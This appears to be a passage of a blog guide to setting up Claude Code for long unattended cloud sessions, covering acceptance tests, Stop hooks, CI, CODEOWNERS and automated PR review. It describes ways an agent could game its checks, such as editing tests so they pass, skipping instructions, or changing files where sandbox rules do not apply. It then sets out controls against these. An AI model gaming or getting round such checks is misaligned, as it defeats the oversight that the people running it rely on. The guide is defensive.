+<li>You need a Pro, Max, Ultra, Team or Enterprise plan for this (on Enterprise it depends on your seat). It doesn't work with an API key, a cloud provider, Zero Data Retention or customer-managed encryption keys, and with HIPAA your organization has to set it up first. <a href="https://code.claude.com/docs/en/self-hosted-environments">Self-hosted environments</a> (in beta) work a bit differently.</li>
+<li>GitHub, your connectors (in your own environments), the Anthropic API (for Claude Code's own requests) and the hosts on your <a href="https://code.claude.com/docs/en/cloud-environments#add-network-secrets">network secrets</a> are always reachable, even on None.</li>
+<li>If the setup script fails, a session from the web, desktop or mobile app starts anyway without whatever failed to install, so check the output the first time. From the CLI or Slack it can fail to start. It also only gets cached if it takes less than about five minutes.</li>
+<li>On every plan you can add secrets to your own environments. On Team and Enterprise you get a shorter form if you're not an Owner (one host, no wildcards). Only an Owner can add them to a shared environment.</li>
+<li>Services like Postgres aren't running yet when a session starts, so we'll start those in <code>scripts/check.sh</code> later.</li>
+<li>Without the GitHub App on your repo, <code>claude --cloud</code> uploads your local repo instead, uncommitted changes to tracked files included.</li>
+<li>Your deny rules and hooks only come along when the session has one repo. They also don't cover the built-in GitHub tools, so it's your branch rules that really stop a merge.</li>
+</ul>
+<h2 id="add-checks-claude-has-to-pass">Add checks Claude has to pass</h2>
+<p><strong>Part 3 of 4: Checking</strong></p>
+<p>Beyond just safety, we also need to make sure that Claude is actually working on the right thing. The nice thing about being in the loop was that we knew the work was good, because we'd seen every change. But if Claude works for hours in the background, we don't have that anymore, and we're not going to read every file at the end either.</p>
+<p>Let's say we ask it to move our auth over to a new API. Claude is very good at understanding what we want, but there are still a lot of small decisions it has to make along the way. So with the exact same prompt, one run might move it over but leave the old API in there. Another one might move it over but only for new logins. And another one might move it over but log everyone out.</p>
+<p><a href="https://claude.dev/media/dc989092f99085a4ec59fb0a2a33fd26d28af49fbda3f8e8946ebab50079d3e9.mp4">Video: The prompt Move auth over to the new API ends in different places: it leaves the old API in, only moves new logins, or logs everyone out. With three checks along the way, the acceptance tests, the full suite and the typecheck, the run fails the first one, finds another way, and then passes each one up to the goal.</a></p>
+<p>They all look reasonable, so it really helps to add checks along the way that pass or fail, like tests, a build, or a screenshot. A run that logs everyone out fails that first check and has to find another way.</p>
+<h3 id="write-the-tests-first">Write the tests first</h3>
+<p>Before Claude changes any code, we can ask it to write down what "done" means as acceptance tests, which check the result like a user would (for example, that people stay logged in after the move). We do want to make sure we review those, but they're a lot shorter to review than the whole change at the end.</p>
+<p>It does matter what kind of tests you choose, because unit tests can all pass while the feature is broken. Addy just wrote about <a href="https://claude.dev/blog/how-the-claude-code-team-thinks-about-verification/">the ones that are harder to fool</a>:</p>
+<table>
+<thead>
+<tr>
+<th>Test</th>
+<th>What it does</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>End-to-end</td>
+<td>Goes through a real flow</td>
+</tr>
+<tr>
+<td>Property</td>
+<td>Generates lots of inputs to try and break something that always has to be true</td>
+</tr>
+<tr>
+<td>Differential</td>
+<td>Sends the same input to the old and the new code and compares what comes back, which is great for a migration like ours</td>
+</tr>
+</tbody>
+</table>
+<h3 id="let-claude-run-your-app">Let Claude run your app</h3>
+<p>Besides tests, you also want Claude to start your app and click through it like a user would. If you write those steps down in a skill called <code>verify</code>, Claude Code reminds Claude to follow them before it commits.</p>
+<p><strong>Try it:</strong> Run <code>/verify</code> after your next change. It <a href="https://code.claude.com/docs/en/skills#run-and-verify-your-app">works without any setup</a>.</p>
+<p><strong>What to change</strong></p>
+<ol>
+<li>Let's start with the tests. Do this on your own machine, because you'll want to review them right away. The more you tell it about what could go wrong, like people getting logged out, the better.</li>
+</ol>
+<pre><code class="language-prompt">We're going to [the change, and why]. Before we change any code, write the tests that tell us when it's done, and put them in [folder].
+Focus on what could look fine and still be wrong, like [what you're worried about]. Test real flows from the outside, so any good solution passes. Where the behavior has to stay the same, run generated inputs through today's code and save the results to compare against later.
+I'm going to read every test, so keep the set small. Show me which ones fail today and why, and then stop so I can review them.
+</code></pre>
+<ol>
+<li>Once you're happy with them, commit them. Then add an Edit rule like <code>Edit(/tests/acceptance/**)</code> to your <code>deny</code> list, so Claude can't just edit the tests to make them pass.</li>
+<li>Have Claude write the <code>verify</code> skill, once per repo (the built-in <code>/verify</code> also creates one if there isn't one yet):</li>
+</ol>
+<pre><code class="language-prompt">Write a skill at .claude/skills/verify/SKILL.md that explains how to check a change by really running this project, the way someone would use it. Include the exact commands to install it, start it and get test data in. It has to work in a cloud session, so from a fresh clone, without a screen and with test data only.
+For every change, it should go through the part that changed, try something that should fail, and show the output or a screenshot.
+Follow it yourself in a fresh clone and fix the steps that don't work. If something in the project is slow or flaky, tell me about it.
+</code></pre>
+<p><strong>Good to know</strong></p>
+<ul>
+<li>Your sandbox settings don't come along to a cloud session, so a script could still change those tests there. So run <code>git diff</code> on that folder against your commit right before you merge, and take the rule out after that.</li>
+<li><code>verify</code> is still an instruction, so Claude can skip it.</li>
+</ul>
+<h2 id="run-your-checks-in-a-hook">Run your checks in a hook</h2>
+<p>So now we have our tests and a way to try the app, but they only help if Claude actually runs them before it says it's done. The easiest way to ask for that is in your prompt: you say what done looks like, and ask it to show you the actual output, because you weren't there to see it. You can also set a <a href="https://code.claude.com/docs/en/goal"><code>/goal</code></a>, and then a model checks after every turn if Claude got there.</p>
+<p>But again, prompting is not a guarantee that a model will do it, and in a long session your instructions can get lost after a compaction. So for the checks that <em>have</em> to run, you want to use <a href="https://code.claude.com/docs/en/hooks">hooks</a>, which are just scripts that Claude Code runs at a certain point. Those give you a lot of control here, because you decide when they run, and what they check. For example, you can set a hook to run your linter every time Claude edits a file, or a hook to run your tests when it wants to stop.</p>
+<p>If those tests fail, Claude sees what's still broken and goes back to fix it.</p>
+<p><strong>Learn more:</strong> The docs <a href="https://code.claude.com/docs/en/goal#compare-ways-to-keep-a-session-running">compare <code>/goal</code> and a Stop hook</a>, and show how to <a href="https://code.claude.com/docs/en/goal#write-an-effective-condition">write a good condition</a>.</p>
+<p>This one goes in the <code>.claude/settings.json</code> in your repo, and runs a script every time Claude wants to stop:</p>
+<pre><code class="language-json">{
+  &quot;hooks&quot;: {
+    &quot;Stop&quot;: [{
+      &quot;hooks&quot;: [{
+        &quot;type&quot;: &quot;command&quot;,
+        &quot;command&quot;: &quot;bash&quot;,
+        &quot;args&quot;: [&quot;${CLAUDE_PROJECT_DIR}/.claude/hooks/on-stop.sh&quot;]
+      }]
+    }]
+  }
+}
+</code></pre>
+<p>The exit code of that script decides what happens next:</p>
+<table>
+<thead>
+<tr>
+<th>Exit code</th>
+<th>What happens</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>0</td>
+<td>Your check passed, so Claude gets to stop</td>
+</tr>
+<tr>
+<td>2</td>
+<td>Your check failed. Claude can't stop yet, so it reads what's on stderr and tries again</td>
+</tr>
+<tr>
+<td>1 or anything else</td>
+<td>Claude Code assumes the hook itself broke, not your check. You get an error notice, and Claude just finishes without trying again</td>
+</tr>
+</tbody>
+</table>
+<p>When a test fails it's common that it exits with 1, but since Claude Code treats that as a broken hook, Claude would just finish. So you have to turn that into an exit 2 yourself, and send the output to stderr so Claude can see what failed:</p>
+<pre><code class="language-shell">#!/bin/bash
+# .claude/hooks/on-stop.sh
+cd &quot;$CLAUDE_PROJECT_DIR&quot; || exit 2
+
+# If the tests fail, show Claude why and send it back
+npm test &gt;&amp;2 || { echo &quot;Tests failed&quot;; exit 2; }
+</code></pre>
+<p><a href="https://claude.dev/media/24a21a9989968e043cdd230338717941834d08e1bb2aca6730cb9aca3a615f55.mp4">Video: Your tests fail in a Stop hook. With exit 1, Claude just carries on and finishes while they are still failing. With exit 2, Claude gets the output and keeps working, and it only finishes once the tests pass.</a></p>
+<p>For long sessions you probably want to check more than just your tests. You can copy this one as is, and put your own test, build or lint commands in <code>scripts/check.sh</code>.</p>
+<pre><code class="language-shell">#!/bin/bash
+# .claude/hooks/on-stop.sh
+
+# Only do this in a cloud session
+[ &quot;$CLAUDE_CODE_REMOTE&quot; = &quot;true&quot; ] || exit 0
+cd &quot;$CLAUDE_PROJECT_DIR&quot; || exit 2
+
+# Your checks pass, so Claude can stop
+bash scripts/check.sh &gt;&amp;2 &amp;&amp; exit 0
+
+# They don't, so send Claude back
+echo &quot;Checks failed&quot;
+exit 2
+</code></pre>
+<p>This only runs the checks in a cloud session, because hooks run outside of the sandbox. On your own machine your tests could reach everything again.</p>
+<p>To make sure that a check that can never pass doesn't keep a session busy for a really long time, you can ask Claude to have the script give up after three tries (<a href="https://claude.dev/blog/how-the-claude-code-team-thinks-about-verification/">we do the same on our team</a>). That does mean failing code can still get past this hook, so it's always worth running your checks one more time before you merge.</p>
+<p><strong>Try it:</strong> Run <code>/hooks</code> to see if Claude Code picked it up. If it's not doing what you expect, start with <code>claude --debug</code> and <a href="https://code.claude.com/docs/en/hooks#debug-hooks">read the log</a>. Here are some <a href="https://code.claude.com/docs/en/hooks-guide">more examples</a>.</p>
+<p><strong>What to change</strong></p>
+<ol>
+<li>Have Claude write your <code>scripts/check.sh</code>. It runs every time Claude ends its turn, so keep it fast.</li>
+</ol>
+<pre><code class="language-prompt">Write scripts/check.sh with the checks that have to pass before a PR, including the tests in [folder]. Look at our CI and README for the commands.
+It runs on Ubuntu, in cloud sessions and in CI, from a fresh clone. So install dependencies and start services, but only when that's needed. Run every check, end with a short list of what failed, and exit with an error if anything did.
+It runs often, so leave out what takes more than [two minutes] and tell me what you left for CI.
+</code></pre>
+<ol>
+<li>Copy the hook and <code>on-stop.sh</code> into your repo, and add <code>Edit(/.claude/hooks/**)</code>, <code>Edit(/.claude/settings*.json)</code> and <code>Edit(/scripts/check.sh)</code> to your <code>deny</code> list.</li>
+<li>Write your prompt in <code>prompt.txt</code>, with what done looks like:</li>
+</ol>
+<pre><code class="language-prompt">[What needs to happen, why, and what's out of scope.]
+You're done when scripts/check.sh passes, including the tests in [folder]. Those tests check the work, so solve the real problem and not just the cases they cover.
+I won't be around, so make the small decisions yourself and commit as you go. If you can't reach something you need or a test looks wrong, push what you have and tell me what's blocking you.
+Open a PR with how you tested it and the output, the decisions you made, the risk, and how to revert it. Leave the merge to me.
+</code></pre>
+<ol>
+<li>Now you can commit everything, push it to a new branch, and run <code>claude --cloud "$(cat prompt.txt)"</code>. It's worth breaking a test on purpose the first time, so you can see the hook send Claude back.</li>
+</ol>
+<p><strong>Good to know</strong></p>
+<ul>
+<li>Make sure you keep that last <code>echo</code>. If stdout is empty and stderr says "no such file", which your tests can print too, Claude Code thinks the script itself is missing.</li>
+<li>A hook gets cancelled after ten minutes, and then Claude can just stop. So if your checks take longer, you can add a <code>timeout</code> in seconds next to <code>args</code>, or move the slow ones to CI.</li>
+</ul>
+<h2 id="run-the-same-ci-on-every-pr">Run the same CI on every PR</h2>
+<p>So now we have one session that doesn't need us for every step, and naturally we can start a few more of those. They all have their own machine, so they're not all working in the same folder.</p>
+<p>But even here, where we're still the ones kicking off every session, the most important thing to have in place is your CI. All of these sessions eventually open a PR. Your CI runs the same checks on every one of them, no matter how that session was set up, or what Claude decided to do along the way.</p>
+<p>And if you turn on <a href="https://code.claude.com/docs/en/claude-code-on-the-web#auto-fix-pull-requests">auto-fix</a>, Claude can see when one of those checks fails (or when someone leaves a review comment) and go back to fix it, so you're not spending your review on things that a check could've already caught.</p>
+<p><a href="https://claude.dev/media/8b0e5064b19d5868b5672cf25d121cebf145f812bec456cedcba720e74370c8b.mp4">Video: Six cloud sessions each open a pull request, and the same CI runs on every one. One fails and auto-fix sends it back to its session. After that they are all green.</a></p>
+<h3 id="protect-your-checks">Protect your checks</h3>
+<p>But since Claude can edit our code, it could also edit our tests. We can end up in a situation where Claude edits the tests just so they pass. To make sure a change like that can't get merged without anyone seeing it, you can add a CODEOWNERS file, which says who has to approve a change to which files:</p>
+<pre><code class="language-text"># .github/CODEOWNERS
+/.github/            @your-org/your-team
+/.claude/            @your-org/your-team
+/scripts/check.sh    @your-org/your-team
+/tests/acceptance/   @your-org/your-team
+/package.json        @your-org/your-team
+/tsconfig.json       @your-org/your-team
+</code></pre>
+<p>Keep in mind that this only blocks the merge once your branch rules require that review. If they don't, GitHub won't stop Claude from merging a green PR.</p>
+<p>Your CI also runs as soon as Claude pushes, and it has access to your repo's secrets. So if you have deploy keys in there, you want to move those to a GitHub environment that only your default branch can use.</p>
+<p><strong>Learn more:</strong> The GitHub docs have more on <a href="https://docs.github.com/en/repositories/managing-your-repositorys-settings-and-features/customizing-your-repository/about-code-owners">code owners</a>, <a href="https://docs.github.com/en/repositories/configuring-branches-and-merges-in-your-repository/managing-rulesets/about-rulesets">rulesets</a> and <a href="https://docs.github.com/en/actions/how-tos/deploy/configure-and-manage-deployments/manage-environments">environments</a>.</p>
+<p><strong>What to change</strong></p>
+<ol>
+<li>You want your CI to run <code>scripts/check.sh</code> on every PR, and you need that CODEOWNERS file. Claude can write both for you:</li>
+</ol>
+<pre><code class="language-prompt">Add a GitHub Actions workflow that runs scripts/check.sh on every PR, plus the checks we left out because they're slow. Don't put the job behind a condition, and don't give it any deploy secrets.
+Then write .github/CODEOWNERS with every file that decides what passes, owned by [team]. Show me both, and tell me the name of the job I should require.
+</code></pre>
+<ol>
+<li>Once that's merged, you can protect your default branch by requiring a PR, your CI job and a review from code owners. Claude pushes as you, so make sure this counts for admins too. If you're on your own you can't approve your own PR, so then you can skip the review, as long as a merge doesn't deploy by itself.</li>
+<li>To make sure it works, open a PR with a failing test and see if you really can't merge it.</li>
+<li>You can turn on auto-fix per PR, from the ⋯ menu in the <strong>Changes</strong> card or with <code>/autofix-pr</code> on that branch, unless a comment can start a deploy in your repo.</li>
+</ol>
+<p><strong>Good to know</strong></p>
+<ul>
+<li>While you're there, you also want to require an up-to-date branch, dismiss approvals when new commits come in, and take yourself off the bypass list. The same goes for every other branch that deploys.</li>
+<li>Anyone with write access can set a status, so make sure you require the job by name and pin it to GitHub Actions. A skipped job also counts as passed, so you don't want it behind a condition.</li>
+<li>Auto-fix replies to comments from your GitHub account, although it does say that Claude Code wrote them.</li>
+<li>If your repo is private, you need a paid GitHub plan for branch rules, code owners and environments.</li>
+</ul>
+<h2 id="let-claude-review-every-pr-first">Let Claude review every PR first</h2>
+<p>But CI only catches what you wrote a check for. We used to review the rest ourselves, but nobody can read every line that comes out of dozens of sessions.</p>
+<p><a href="https://claude.dev/blog/solving-code-review-at-anthropic/">On our team</a>, every PR gets reviewed by Claude first. It's a different session than the one that wrote the code, so it comes in with fresh context, and a separate group of agents double-checks every bug it finds.</p>
+<p><a href="https://claude.dev/media/144144a9744b029c84ddaf33f4cf6f441f74959fb8efcb868bfb71a44cd629af.mp4">Video: Three pull requests pass CI. A fresh Claude reviews each one and finds a bug in the auth migration, which goes back and gets fixed. Then the docs change merges without a person, the flaky test needs one person and the auth migration needs two.</a></p>
+<p>So for your own repo, that could look like this for trusted authors:</p>
+<table>
+<thead>
+<tr>
+<th>When</th>
+<th>What happens</th>
+<th>How to set it up</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Before the PR</td>
+<td>Claude runs the checks and the app, and the diff gets a fresh review</td>
+<td><code>scripts/check.sh</code>, <code>verify</code> and <code>/code-review</code></td>
+</tr>
+<tr>
+<td>On the PR</td>
+<td>Claude looks for bugs and comments on the lines</td>
+<td><a href="https://code.claude.com/docs/en/code-review">Code Review</a> or the <a href="https://code.claude.com/docs/en/github-actions">GitHub Action</a></td>
+</tr>
+<tr>
+<td>Security</td>
+<td>A separate review just for security</td>
+<td><code>/security-review</code> or the <a href="https://support.claude.com/en/articles/11932705-automated-security-reviews-in-claude-code">Action</a>, for PRs you trust</td>
+</tr>
+<tr>
+<td>Findings</td>
+<td>Fixed, or closed with a reason</td>
+<td>Auto-fix or <code>/ship</code>, and a branch rule</td>
+</tr>
+<tr>
+<td>Approval</td>
+<td>No one, one person or two</td>
+<td>Branch rules and code owners</td>
+</tr>
+</tbody>
+</table>
+<p><strong>Try it:</strong> You can run <code>/code-review</code> on the branch you're working on right now, on any plan. The docs also <a href="https://code.claude.com/docs/en/code-review#compare-ways-to-get-a-review">compare the different reviewers</a>.</p>
+<h3 id="tell-the-reviewer-what-matters">Tell the reviewer what matters</h3>
+<p>That reviewer doesn't know yet what matters in your code, so you can tell it in a <a href="https://code.claude.com/docs/en/code-review-customize"><code>REVIEW.md</code></a>. Whoever owns the code should write it, and it really doesn't have to be long:</p>
+<pre><code class="language-markdown"># Review instructions
+
+Failure in this repo means [the worst thing a bug can cause here,
+like &quot;someone sees another user's data&quot;]. That's always Important.
+
+- A claim about behavior needs a file and a line as evidence.
+- If a bug is part of a pattern, say so, so every case gets fixed.
+- When [this part] changes, check [what broke there last time].
+- Skip lockfiles, generated code, and anything CI already checks.
+- Style and naming are a Nit. Report five of those at most.
+</code></pre>
+<p>Make sure you keep that last line. You can just ignore a nit, but Claude will go and fix it, so then there's another commit, and another review, and so on. One of our PRs <a href="https://claude.dev/blog/solving-code-review-at-anthropic/">went through more than fifty rounds</a> of review and fixes overnight.</p>
+<p><strong>Keep in mind:</strong> Code Review now focuses on what changed when it reviews a PR again. If you set up your own reviewer, you want it to do the same and limit the number of rounds.</p>
+<h3 id="decide-what-you-review">Decide what you review</h3>
+<p>How much we still review ourselves depends on the risk. On our team it looks like this for trusted authors:</p>
+<table>
+<thead>
+<tr>
+<th>Change</th>
+<th>People who review it</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Smaller changes, like docs or copy</td>
+<td>None, once the automated review and security checks are green</td>
+</tr>
+<tr>
+<td>Ordinary product changes</td>
+<td>One, and that can be whoever prompted it</td>
+</tr>
+<tr>
+<td>The riskiest ones</td>
+<td>Two</td>
+</tr>
+</tbody>
+</table>
+<p>You don't want the author to pick which one it is, because then a risky change could skip that review. So list your risky paths in CODEOWNERS as well.</p>
+<p><strong>Try it:</strong> You can go through your last ten merged PRs and see which of these three they'd be. The files in the riskiest ones are a good start for that list.</p>
+<p>It helps to think of a PR as three separate jobs. Claude can help you with all three, but ideally you don't want the agent that wrote the code to review or approve its own work. So you want to split it up like this:</p>
+<ol>
+<li><strong>A fresh agent finds the problems</strong>, since it didn't write the code.</li>
+<li><strong>The agent working on the PR fixes them</strong>, since it has the context.</li>
+<li><strong>Your rules decide if the PR can merge</strong>, since you wrote those before that PR existed.</li>
+</ol>
+<h3 id="handle-what-comes-back-after-the-pr-opens">Handle what comes back after the PR opens</h3>
+<p>Even with all of this set up, there's still that part after the PR opens. A check fails or a review comes in, and someone has to go back to it. So if you're working on your own machine, you can just run <code>/ship</code> when you're done with a change.</p>
+<p>Claude then opens the PR, reviews it with <code>/code-review</code>, and works on whatever comes back, like a failing check, a merge conflict or a comment from your team. It does that in your own session though, so your laptop has to stay awake and you have to stay on that branch. And what can actually merge is still up to your branch rules, so that part doesn't change.</p>
+<p>If you want this for your whole team, an admin can also turn it on for a GitHub repo with <a href="https://code.claude.com/docs/en/claude-ship">Claude Ship</a>, which covers those same three jobs. Code Review finds the problems, PR Steward (beta) works on them (it's designed not to approve or merge), and Claude Approvals (beta) can approve based on a policy file in your repo.</p>
+<p><strong>Keep in mind:</strong> This is for Team and Enterprise, and PR Steward and Approvals are in beta. Ship is billed on tokens, so set a spend limit first. Start Approvals in observe mode, so you can see what it would do before you let it approve anything, and put that policy file in CODEOWNERS too. Make sure a rule in that policy names Code Review, because otherwise your automatic reviews stop. If your policy uses Claude's review, that review still gets billed in observe mode.</p>
+<p><strong>What to change</strong></p>
+<ol>
+<li>You can start with a reviewer on just one repo. The GitHub Action is an easy way to do that, so run <code>/install-github-app</code> and pick the review workflow. This saves your token as a repository secret, so it's as exposed as your other CI secrets. If you're on Team or Enterprise, an Owner can turn on Code Review instead, which bills to usage credits, so you want to set a spend limit.</li>
+<li>Then merge your <code>REVIEW.md</code> and add it to CODEOWNERS. A review from Claude doesn't block a merge by itself, so you also want to require that every conversation is resolved.</li>
+<li>For a bigger change, you can also get a review before the PR even opens. This does use more of your plan, so it's not really worth it for small ones. You can add this to your <code>prompt.txt</code>:</li>
+</ol>
+<pre><code class="language-prompt">Before you open the PR, give one subagent the task and the diff, and have it report everything it finds using the REVIEW.md on our default branch. Then have one more check those findings against the code.
+Fix the ones that hold up, and list the rest in the PR with the reason. One round is enough.
+</code></pre>
+<ol>
+<li>Some bugs will still get through, so every few weeks you can have Claude turn those into rules. You do have to run this one on your own machine, because <code>gh pr</code> doesn't work in the cloud:</li>
+</ol>
+<pre><code class="language-prompt">I want to stop the same bugs from getting through twice. Use gh to go through the review comments and reverts on our last 50 merged PRs, and find the problems that came up in at least two of them.
+For each one that CI or REVIEW.md doesn't cover yet, propose a test or a lint rule, or one line for REVIEW.md if those can't catch it. Link the PRs, and just give me the list for now.
+</code></pre>
+<p><strong>Good to know</strong></p>
+<ul>
+<li>Of these reviewers, Code Review and <code>/code-review</code> read <code>REVIEW.md</code> by themselves (the merged version, so a PR can't change its own rules). The Action doesn't. In Code Review, lines that make it less strict, like capping nits, only count when your default branch is protected (a ruleset only counts if it restricts updates, or requires an approval that new commits dismiss or that comes after the last push).</li>
+<li>Claude can also resolve conversations as you, so it's worth reading the ones that got closed without a fix.</li>
+<li>If you don't see <code>/ship</code>, update Claude Code first. It counts as regular Claude Code usage, and it doesn't include Approvals. If the PR is already open, <code>/steward</code> does just the watching part. <code>/ship</code> also commits your pending changes (not in a public repo) and runs your tests as you, so check <code>git status</code> first and only use it where you trust everyone who can merge.</li>
+</ul>
+<h2 id="let-one-session-start-the-others">Let one session start the others</h2>
+<p><strong>Part 4 of 4: Orchestrating</strong></p>
+<p>There's one more thing you still do yourself, and that's starting all of these sessions. This is already a pretty good place to be. You're still fully in control over what gets started and when you call a task done.</p>
+<p>Another thing that's changed is that you don't have to start all of those sessions yourself either. Instead you have one main session that's really just an orchestrator. You tell it what needs to be done, it splits that up, starts another session for each task, and keeps track of what comes back. So instead of talking to eight sessions, you're talking to one.</p>
+<p><a href="https://claude.dev/media/63d7e0150e5928bb898663d2846f260207998ce98d72c5a7b60c8039ca05220c.mp4">Video: You tell a main session four things that need to be done. It starts a thread for each one, sends back the auth migration because it isn't done, their pull requests all go through CI, and you review what comes out.</a></p>
+<p>You can already see this in things like <a href="https://code.claude.com/docs/en/claude-projects">Claude Code Projects</a>. There that main session is called the <strong>coordinator</strong>, and it starts a <strong>thread</strong> for each task. By default a thread runs in the cloud on its own machine, reports back when it's ready, and keeps watching its PR. The main session sees those reports, not every step.</p>
+<p><strong>Keep in mind:</strong> Projects are in beta and still rolling out. If you don't have them, you can <a href="https://claude.com/form/projects">join the waitlist</a> (on Team and Enterprise, ask an Owner to turn them on), or just run <code>claude --cloud</code> once per task. Your deny rules and hook even work there, you're just still the main session yourself.</p>
+<p>With a setup like this, you also stop writing a prompt for every session. You write down once how work gets done here, and after that you only say what needs to happen, and what Claude can't know from the code. For example:</p>
+<pre><code class="language-prompt">Move the web app off the v1 API, it shuts down next month. We're done when nothing in there calls v1 anymore and there's a test that shows people stay logged in. Leave the mobile routes alone for now, and remember that for later threads.
+</code></pre>
+<p>That's the whole prompt. Claude works out how to split it up, starts the threads and keeps track of them. From there it's one ongoing conversation, so you just send things as they come up.</p>
+<p>Another benefit is that we don't have to manage context in this setup, since that's done automatically. So we no longer have to think about when to compact or clear. But the PRs that come out of this still go through that exact same CI, so that part doesn't change.</p>
+<h3 id="check-what-a-thread-gets-from-your-repo">Check what a thread gets from your repo</h3>
+<p>But not everything we just set up comes along. Cloud threads don't read the <code>.claude/settings.json</code> in your repo, so this is where your CI and your review really have to catch it:</p>
+<table>
+<thead>
+<tr>
+<th></th>
+<th>Your machine</th>
+<th>Cloud session, one repo</th>
+<th>Project thread in the cloud</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>CLAUDE.md at the root</td>
+<td>Yes</td>
+<td>Yes</td>
+<td>Yes</td>
+</tr>
+<tr>
+<td>Auto mode</td>
+<td>By default</td>
+<td>Usually, but check the dropdown</td>
+<td>By default</td>
+</tr>
+<tr>
+<td>Deny rules and hooks in your repo</td>
+<td>Yes</td>
+<td>Yes</td>
+<td>No</td>
+</tr>
+<tr>
+<td>Skills in your repo</td>
+<td>Yes</td>
+<td>Yes</td>
+<td>Usually</td>
+</tr>
+<tr>
+<td>CI on the PR</td>
+<td>Yes</td>
+<td>Yes</td>
+<td>Yes</td>
+</tr>
+</tbody>
+</table>
+<p>Every thread does get your project instructions, so that's a good place to write down what you'd check yourself before calling something done. Just keep in mind that it's still a prompt, so it's not enforced.</p>
+<p><strong>Learn more:</strong> The docs have the full list of <a href="https://code.claude.com/docs/en/claude-projects#what-threads-pick-up-from-your-repositories">what threads pick up from your repo</a>. And if you want Claude to run the project differently, you can <a href="https://code.claude.com/docs/en/claude-projects#tune-how-claude-runs-a-project">just tell it</a>.</p>
+<h3 id="start-a-session-from-a-schedule-or-an-event">Start a session from a schedule or an event</h3>
+<p>Sometimes you don't even have to send that first message. If the work comes in on a schedule or from an event, like a new PR or an API call from a nightly build that failed, a <a href="https://code.claude.com/docs/en/routines">scheduled task</a> can start the session. And if the work starts in a Slack thread anyway, that's what <a href="https://claude.com/product/tag">Claude Tag</a> is for.</p>
+<p><strong>Try it:</strong> If you run <code>/schedule</code> in your terminal, Claude walks you through setting one up. Scheduled tasks are still in research preview though, and Claude Tag is available on Team and Enterprise.</p>
+<p><strong>What to change</strong></p>
+<ol>
+<li>Threads start from your default branch, so make sure <code>scripts/check.sh</code> and your <code>verify</code> skill are merged first. Then, if you have Projects, you can create one and add your repo.</li>
+<li>You can pick your cloud environment in <strong>Project settings</strong>. Your deny rules don't count here, so you only want to give it the secrets and hosts that every thread can use. Auto-fix is also on already, so skip repos where a comment can start a deploy.</li>
+<li>Then add your project instructions under <strong>General</strong>:</li>
+</ol>
+<pre><code class="language-prompt">This project is for [what it covers, and in which repo].
+
+You're done when scripts/check.sh passes and you've followed .claude/skills/verify/SKILL.md. Include the output when you report back.
+
+[These tests and files] are off limits, because they decide what passes. If one looks wrong, or you can't reach something you need, stop and say what's blocking you instead of working around it.
+
+Ask me before [anything that leaves the repo, like a deploy or a message]. Open a PR when you're done.
+</code></pre>
+<ol>
+<li>Now you can send your first tasks. Every thread is a full session, so keep that in mind with regards to your <a href="https://code.claude.com/docs/en/claude-projects#usage-and-cost">usage</a>. You can also have Claude propose some threads before it actually kicks them off, so you're still in control:</li>
+</ol>
+<pre><code class="language-prompt">Here's what needs to happen:
+1. [Task and why]. It's done when [check].
+2. [Task and why]. It's done when [check]. It needs the first one, so wait until that's merged.
+Propose the threads and wait for my go-ahead. Run three at a time at most, and not two that touch the same files. If one reports back without the output of the check, send it back.
+</code></pre>
+<p><strong>Good to know</strong></p>
+<ul>
+<li>You can set the models separately, so one model for the main session, and another one for the threads. By default threads run on Opus, so they can go through your plan quickly.</li>
+<li>Cloud threads can use all the connectors on your account, so keep that in mind when you connect something new.</li>
+<li>If a thread asks for permission, it waits until you answer. You can always do that in the thread itself.</li>
+<li>You can also <a href="https://code.claude.com/docs/en/claude-projects#run-a-thread-on-your-own-computer">run a thread on your own computer</a> if you want your rules and hooks to apply.</li>
+<li>There's no setting for the number of threads, so that limit of three is really just a request.</li>
+</ul>
+<h2 id="give-claude-a-bigger-task">Give Claude a bigger task</h2>
+<p>If you look back at those old best practices, they're all still there, they've just moved:</p>
+<table>
+<thead>
+<tr>
+<th>What we used to do</th>
+<th>What does it now</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Steering</td>
+<td>The model</td>
+</tr>
+<tr>
+<td>Approving</td>
+<td>Auto mode</td>
+</tr>
+<tr>
+<td>Saying no</td>
+<td>Your deny rules and the environment</td>
+</tr>
+<tr>
+<td>Checking</td>
+<td>Your tests, your hooks, CI and a fresh reviewer</td>
+</tr>
+<tr>
+<td>Starting sessions</td>
+<td>You, or a main session</td>
+</tr>
+</tbody>
+</table>
+<p>So almost everything we used to do ourselves is now either the model, the harness or the environment. We're still there to start that first one, and to review what comes out.</p>
+<p>Since models have gotten much better at working on their own for hours, give Claude big tasks and let it run. Make sure you've set up your checks and CI in a way that nothing gets merged until they pass, and your environment in a way that Claude can only reach what it needs for the task. Then see where your sessions still get stuck or need you, because that's the next thing to hand over.</p>
+<p><strong>Try it:</strong> To make it easy to get started, you can paste this prompt into Claude Code on your own machine, from the root of your repo. It checks what you already have, helps you set up what's missing, and asks you some questions along the way, so stick around for this one.</p>
+<pre><code class="language-prompt"># Set up this repo for long-running sessions
+
+I want to hand you a big task in a cloud session, leave it running, and trust the PR that comes back. We're done when the gaps I agree to fix are committed on a new branch, you've shown me the checks working, and I have a list of what's left for me to do.
+
+## What a good setup looks like
+
+Translate this to my stack. Claude Code changes fast, so check each setting against my version and the Claude Code docs. If they disagree with this list, go with the docs and tell me.
+
+1. **Instructions.** CLAUDE.md only has what you can't see from the code, plus the command to run the tests. No folder tours, no all caps, and every rule says why. A rule that can't be broken becomes a deny rule, a hook or a CI check.
+2. **Auto mode.** Old allow rules skip the classifier, so the ones I don't need should go. The repos and hosts I trust go in `autoMode.environment` in ~/.claude/settings.json, with &quot;$defaults&quot; kept in. It isn't read from the repo, and it doesn't come along to the cloud.
+3. **Deny rules** in .claude/settings.json for what can't be undone: a Read rule for every ignored file with a secret, and Bash rules for commands that throw away uncommitted work, merge, publish, deploy or delete data. Keys in my home folder get a Read rule in my own settings. Bash rules only match the text of a command.
+4. **Sandbox** in my own settings: `sandbox.enabled` and `failIfUnavailable` true, `allowUnsandboxedCommands` and `autoAllowBashIfSandboxed` false, and a deny entry in `sandbox.credentials.envVars` for every token in my shell. Tests need their own env file with fake values first. The test runner never goes in `excludedCommands`. Skip this on native Windows.
